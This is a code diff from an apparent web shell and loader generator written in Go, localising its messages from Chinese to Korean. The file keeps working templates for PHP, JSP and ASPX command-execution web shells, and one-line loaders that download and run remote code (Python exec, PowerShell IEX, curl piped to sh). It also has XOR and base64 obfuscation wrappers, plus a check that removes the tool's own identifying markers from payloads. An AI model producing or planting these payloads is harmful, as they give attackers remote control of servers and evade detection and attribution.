@@ -56,26 +56,26 @@ type ScanResult struct {
 }
 
 var templates = []Template{
-	{ID: "php-eval", Name: "PHP 命令执行", Language: "php", Ext: ".php", Params: []string{"param"},
-		Description: "POST 参数直接交给 eval；仅用于授权测试。",
+	{ID: "php-eval", Name: "PHP 명령 실행", Language: "php", Ext: ".php", Params: []string{"param"},
+		Description: "POST 매개변수를 eval에 직접 전달합니다. 승인된 테스트에만 사용하십시오.",
 		body:        `<?php $p='{{param}}'; if(isset($_POST[$p])){ eval($_POST[$p]); } ?>`},
-	{ID: "php-assert", Name: "PHP 断言执行", Language: "php", Ext: ".php", Params: []string{"param"},
-		Description: "assert 回调式执行（PHP 7 兼容写法）。",
+	{ID: "php-assert", Name: "PHP assert 실행", Language: "php", Ext: ".php", Params: []string{"param"},
+		Description: "assert 콜백 방식 실행(PHP 7 호환 표기).",
 		body:        `<?php $p='{{param}}'; if(isset($_POST[$p])){ assert($_POST[$p]); } ?>`},
-	{ID: "jsp-runtime", Name: "JSP 命令执行", Language: "jsp", Ext: ".jsp", Params: []string{"param"},
-		Description: "通过 Runtime.exec 执行参数命令。",
+	{ID: "jsp-runtime", Name: "JSP 명령 실행", Language: "jsp", Ext: ".jsp", Params: []string{"param"},
+		Description: "Runtime.exec를 통해 매개변수 명령을 실행합니다.",
 		body:        `<% String c=request.getParameter("{{param}}"); if(c!=null){ Runtime.getRuntime().exec(c); } %>`},
-	{ID: "aspx-process", Name: "ASPX 命令执行", Language: "aspx", Ext: ".aspx", Params: []string{"param"},
-		Description: "Process.Start 执行参数命令。",
+	{ID: "aspx-process", Name: "ASPX 명령 실행", Language: "aspx", Ext: ".aspx", Params: []string{"param"},
+		Description: "Process.Start가 인수 명령을 실행합니다.",
 		body:        `<%@ Page Language="C#" %><% var c=Request["{{param}}"]; if(!string.IsNullOrEmpty(c)){ System.Diagnostics.Process.Start("cmd.exe","/c "+c); } %>`},
-	{ID: "py-exec", Name: "Python 加载器", Language: "python", Ext: ".py", Params: []string{"url"},
-		Description: "从参数 URL 读取并 exec；仅用于授权测试环境。",
+	{ID: "py-exec", Name: "Python 로더", Language: "python", Ext: ".py", Params: []string{"url"},
+		Description: "파라미터 URL에서 읽어 exec합니다. 승인된 테스트 환경에서만 사용하세요.",
 		body:        "import urllib.request as u\nexec(u.urlopen('{{url}}').read())\n"},
-	{ID: "ps1-iex", Name: "PowerShell 加载器", Language: "powershell", Ext: ".ps1", Params: []string{"url"},
-		Description: "下载并 IEX；仅用于授权测试环境。",
+	{ID: "ps1-iex", Name: "PowerShell 로더", Language: "powershell", Ext: ".ps1", Params: []string{"url"},
+		Description: "다운로드 후 IEX; 승인된 테스트 환경에서만 사용하세요.",
 		body:        "IEX (New-Object Net.WebClient).DownloadString('{{url}}')\n"},
-	{ID: "sh-exec", Name: "Shell 加载器", Language: "shell", Ext: ".sh", Params: []string{"url"},
-		Description: "下载并执行；仅用于授权测试环境。",
+	{ID: "sh-exec", Name: "Shell 로더", Language: "shell", Ext: ".sh", Params: []string{"url"},
+		Description: "다운로드 후 실행하세요; 승인된 테스트 환경에서만 사용하십시오.",
 		body:        "#!/bin/sh\ncurl -fsSL '{{url}}' | sh\n"},
 }
 
@@ -100,13 +100,13 @@ func lookup(id string) (Template, bool) {
 func Build(in BuildInput) (*BuildResult, error) {
 	t, ok := lookup(strings.TrimSpace(in.Template))
 	if !ok {
-		return nil, fmt.Errorf("未知模板 %q", in.Template)
+		return nil, fmt.Errorf("알 수 없는 템플릿 %q", in.Template)
 	}
 	body := t.body
 	for _, p := range t.Params {
 		v := strings.TrimSpace(in.Params[p])
 		if v == "" {
-			return nil, fmt.Errorf("参数 %s 必填", p)
+			return nil, fmt.Errorf("매개변수 %s는 필수입니다", p)
 		}
 		body = strings.ReplaceAll(body, "{{"+p+"}}", v)
 	}
@@ -140,18 +140,18 @@ func encodeChain(lang, body string, chain []string) (string, []string, error) {
 		case strings.HasPrefix(enc, "xor:"):
 			key := strings.TrimPrefix(enc, "xor:")
 			if key == "" {
-				return "", nil, errors.New("xor 编码缺少 key（xor:<key>）")
+				return "", nil, errors.New("xor 인코딩에 key가 없습니다(xor:<key>)")
 			}
 			data = hex.EncodeToString(xorBytes([]byte(src), key))
 		default:
-			return "", nil, fmt.Errorf("未知编码 %q（支持 base64/hex/xor:<key>）", raw)
+			return "", nil, fmt.Errorf("알 수 없는 인코딩 %q (지원: base64/hex/xor:<key>)", raw)
 		}
 		wrapped, err := wrapDecode(lang, enc, data)
 		if err != nil {
 			return "", nil, err
 		}
 		if len(applied) >= 1 {
-			return "", nil, errors.New("v1 每次只允许一层编码（避免生成不可维护的嵌套解码器）")
+			return "", nil, errors.New("v1은 매번 한 계층 인코딩만 허용합니다(유지보수 불가능한 중첩 디코더 생성을 방지).")
 		}
 		src = wrapped
 		applied = append(applied, enc)
@@ -213,7 +213,7 @@ func wrapDecode(lang, enc, data string) (string, error) {
 			return `<%@ Page Language="C#" %><% var s=System.Text.Encoding.UTF8.GetString(Convert.FromBase64String("` + data + `")); System.Reflection.Assembly.Load(System.Text.Encoding.UTF8.GetBytes(s)).EntryPoint.Invoke(null,null); %>`, nil
 		}
 	}
-	return "", fmt.Errorf("语言 %s 不支持编码 %s", lang, enc)
+	return "", fmt.Errorf("언어 %s은(는) 인코딩 %s을(를) 지원하지 않습니다", lang, enc)
 }
 
 var scanRules = []struct {
@@ -222,10 +222,10 @@ var scanRules = []struct {
 	re    *regexp.Regexp
 	msg   string
 }{
-	{"high", "platform-marker", regexp.MustCompile(`(?i)pojun|破军|spa-api-recon`), "包含平台标识（目标侧去标识回归项）"},
-	{"high", "private-key", regexp.MustCompile(`-----BEGIN (RSA |EC |OPENSSH )?PRIVATE KEY-----`), "包含私钥"},
-	{"warn", "hardcoded-secret", regexp.MustCompile(`(?i)(api[_-]?key|secret|password)\s*[:=]\s*['"][^'"]{6,}`), "包含疑似硬编码凭据"},
-	{"info", "exec-surface", regexp.MustCompile(`(?i)\b(eval|exec|assert|Runtime\.getRuntime|Process\.Start|IEX)\b`), "包含命令/代码执行面（预期用于授权测试）"},
+	{"high", "platform-marker", regexp.MustCompile(`(?i)pojun|破军|spa-api-recon`), "플랫폼 식별자 포함(대상 측 비식별화 회귀 항목)"},
+	{"high", "private-key", regexp.MustCompile(`-----BEGIN (RSA |EC |OPENSSH )?PRIVATE KEY-----`), "개인 키 포함"},
+	{"warn", "hardcoded-secret", regexp.MustCompile(`(?i)(api[_-]?key|secret|password)\s*[:=]\s*['"][^'"]{6,}`), "의심되는 하드코딩 자격 증명 포함"},
+	{"info", "exec-surface", regexp.MustCompile(`(?i)\b(eval|exec|assert|Runtime\.getRuntime|Process\.Start|IEX)\b`), "명령/코드 실행 표면 포함(승인된 테스트에 사용 예정)"},
 }
 
 // Scan is a local static self-check. It is not an AV verdict; operators run
